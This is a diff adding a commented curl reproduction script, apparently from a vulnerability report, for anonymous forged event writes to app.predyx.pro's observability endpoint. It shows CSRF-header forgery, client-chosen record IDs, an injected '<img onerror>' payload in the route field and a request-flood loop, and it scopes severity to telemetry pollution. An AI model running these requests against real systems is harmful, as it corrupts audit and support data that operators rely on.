@@ -1,0 +1,67 @@
+# ── 前置 ──────────────────────────────────────────────
+# 目标: https://app.predyx.pro 可达
+# 凭据: 无（零账号 / 零 Cookie / 零 Token）
+# 必备头: Origin: https://app.predyx.pro  或  Sec-Fetch-Site: same-origin
+#         （二者均为客户端可控，服务端只做浏览器语义比对，不是认证）
+# 信道: 有记录/mitm 代理时 curl --noproxy '*'
+
+# ── 1) 主判据：匿名写入 ───────────────────────────────
+curl -sS --noproxy '*' --http1.1 -D - \
+  -X POST 'https://app.predyx.pro/api/observability/operation-events' \
+  -H 'Content-Type: application/json' \
+  -H 'Origin: https://app.predyx.pro' \
+  --data-binary '{"event_id":"probe-1","event_type":"recovery_failed","route":"/portfolio","timestamp":"2026-11-18T22:14:00.000Z"}'
+# → HTTP/1.1 202 Accepted
+#   {"accepted":true,"id":"probe-1"}
+
+# ── 2) 证明 CSRF 门槛可伪造（不是认证边界）────────────
+# (a) 不提供 Origin，仅伪造 Sec-Fetch-Site
+curl -sS --noproxy '*' --http1.1 -o - -w '\n%{http_code}\n' \
+  -X POST 'https://app.predyx.pro/api/observability/operation-events' \
+  -H 'Content-Type: application/json' -H 'Sec-Fetch-Site: same-origin' \
+  --data-binary '{"event_id":"probe-2","event_type":"center_opened","route":"/portfolio","timestamp":"2026-11-18T22:10:00.000Z"}'
+# → 202 {"accepted":true,"id":"probe-2"}
+#
+# (b) 仅 Referer: https://app.predyx.pro/portfolio        → 202
+# (c) Sec-Fetch-Site: none                                → 202
+# (d) Origin: https://partners.predyx.pro（同族子域）      → 202
+#
+# (e) 负对照：Origin: https://evil.example
+#     → 403 {"error":{"code":"CSRF_ORIGIN_REJECTED","message":"The request origin is not allowed"}}
+
+# ── 3) 内容与主键全由客户端控制 ────────────────────────
+# event_id 原样当记录 id 回显，且是幂等键/主键：
+#   {"event_id":"pwned-by-attacker", ...} → 202 {"accepted":true,"id":"pwned-by-attacker"}
+#   同一 event_id 重放 / 换 body 重复提交 → 202，返回同一条
+# route 可存任意字符串（未转义进入 telemetry）：
+#   "route":"/portfolio\"><img src=x onerror=alert(1)>"   → 202
+# timestamp 任意：
+#   "2099-12-31T23:59:59.999Z" → 202；"2000-01-01T00:00:00.000Z" → 202
+# 身份字段被严格 schema 拒绝：
+#   带 user_id / wallet → 4xx，不能伪造“某用户发起”的事件
+
+# ── 4) 无速率限制 ─────────────────────────────────────
+for i in $(seq 1 20); do
+  curl -sS --noproxy '*' -o /dev/null -w "$i %{http_code}\n" \
+    -X POST 'https://app.predyx.pro/api/observability/operation-events' \
+    -H 'Content-Type: application/json' -H 'Origin: https://app.predyx.pro' \
+    --data-binary "{\"event_id\":\"flood-$i\",\"event_type\":\"withdraw_submit_failed\",\"route\":\"/portfolio\",\"timestamp\":\"2026-11-18T22:20:00.000Z\"}"
+done
+# → 20/20 202 {"accepted":true,...}，无 429 / 无 Retry-After
+
+# ── 5) 读取面（阴性，勿外推）──────────────────────────
+# GET /api/observability/operation-events                  → 405
+# /api/observability/{events,audit,logs,metrics,traces,summary,stats,health,ingest} → 404
+# GET /api/partners/audit  匿名 → 401；非 partner 会话 → 404 {"code":"AUDIT_UNAVAILABLE","message":"not_found"}
+# ⇒ 只能确认「匿名污染 + 存储型注入候选」；跨用户可见性 / 下游转义未证实，
+#   报告按“审计/telemetry 数据污染”定级，勿升级为 XSS
+
+# ── 6) 失败常见原因 ───────────────────────────────────
+# - 漏 Origin 且漏 Sec-Fetch-Site → 403 CSRF_ORIGIN_REJECTED（最常见假阴性）
+# - body 里塞 user_id / wallet 被 schema 拒 → 误判“接口不通”，去掉后重试
+# - 走 mitm 代理导致 TLS/回包异常 → --noproxy '*'
+# - HTTP/2 客户端复现异常时换 curl --http1.1 对照
+
+# ── 危害定位 ─────────────────────────────────────────
+# 匿名无限量写入伪造操作事件（recovery_failed / withdraw_submit_failed / center_opened 等）
+# → 支持与审计 telemetry 被污染、事件 id 可伪造导致溯源/幂等失效
